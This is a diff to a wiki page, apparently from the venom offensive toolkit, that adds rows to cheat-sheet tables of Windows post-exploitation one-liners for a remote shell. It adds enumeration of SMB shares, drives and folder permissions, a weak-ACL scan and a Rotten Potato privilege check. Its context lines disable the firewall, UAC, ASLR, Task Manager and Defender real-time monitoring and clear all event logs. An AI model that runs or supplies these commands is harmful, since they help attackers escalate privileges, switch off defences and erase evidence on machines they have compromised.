@@ -43,6 +43,7 @@
 |cmdline|Description|
 |---|---|
 |cmd /R netsh advfirewall show allprofiles|List of firewall rules|
+|Get-SmbShare\|Select-Object Name,Path,Description|List SMB shares|
 |python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
 |NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 |cmd /R ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
@@ -64,6 +65,7 @@
 |Get-EventLog -LogName "Windows Powershell" -newest 10|List last 10 powershell eventlogs|
 |wevtutil el \| Foreach-Object {wevtutil cl "$_"}|Clear windows event logs|
 |cmd /R shutdown /r /c "my shutdown msg" /t 10|shutdown remote pc in 10 seconds|
+|Get-PSDrive -PSProvider 'FileSystem'\|Select-Object Name,Used,Free,Root\|Format-Table|List Remote-Host Drives Available|
 |Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force|Disable remote UAC|
 |Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
 |cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
@@ -76,9 +78,12 @@
 |cmdline|Description|
 |---|---|
 |whoami /priv| To see what tokens we have|
+|icacls "$Env:programfiles"|List Remote-Host Folder Permissions|
 |Set-MpPreference -DisableRealtimeMonitoring $true|Disable AV Real time Monitoring|
 |$IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "Running under Administrator Privileges"}Else{write-host "Running under UserLand Privileges"}|Check shell privileges|
 |gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*"'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
+|icacls $env:programfiles\* > $env:tmp\WeakDirs.txt;$check_ACL = get-content $env:tmp\WeakDirs.txt\|findstr /I /C:"Everyone:"\|findstr /I /C:"(F)";If($check_ACL){Get-Content $env:tmp\WeakDirs.txt;remove-item $env:tmp\WeakDirs.txt -Force}|List Folder(s) Weak Permissions Recursive.|
+|cmd /R whoami /priv\|findstr /i /C:"SeImpersonatePrivilege" /C:"SeAssignPrimaryPrivilege" /C:"SeTcbPrivilege" /C:"SeBackupPrivilege" /C:"SeRestorePrivilege" /C:"SeCreateTokenPrivilege" /C:"SeLoadDriverPrivilege" /C:"SeTakeOwnershipPrivilege" /C:"SeDebugPrivileges" > dellog.txt;$check_ACL = get-content dellog.txt\|findstr /i /C:"Enabled";If($check_ACL){echo "[i] Rotten Potato Vulnerable Settings Found [Enabled] ..`n" > test.txt;Get-Content test.txt;Remove-Item test.txt -Force;Get-Content dellog.txt;remove-item dellog.txt -Force}|Search for Rotten Potato Vulnerability.|
 
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
